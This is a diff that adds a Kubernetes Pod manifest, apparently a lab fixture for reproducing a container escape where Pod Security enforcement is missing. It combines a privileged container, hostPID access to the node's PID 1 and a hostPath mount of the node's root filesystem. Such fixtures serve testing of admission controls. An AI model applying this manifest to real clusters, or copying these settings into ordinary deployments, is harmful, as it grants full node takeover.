@@ -1,0 +1,24 @@
+# Attack pod: privileged container + the node's root filesystem mounted at /host.
+# Apply it in a namespace WITHOUT Pod Security enforcement to reproduce the escape.
+# Lab use only. Never run this on a cluster you do not own.
+apiVersion: v1
+kind: Pod
+metadata:
+  name: evil-pod-hostpath
+  namespace: attack-lab
+spec:
+  hostPID: true          # lets nsenter reach PID 1 of the node
+  containers:
+    - name: evil
+      image: ubuntu:24.04
+      command: ["sleep", "infinity"]
+      securityContext:
+        privileged: true
+      volumeMounts:
+        - name: host-root
+          mountPath: /host
+  volumes:
+    - name: host-root
+      hostPath:
+        path: /
+        type: Directory
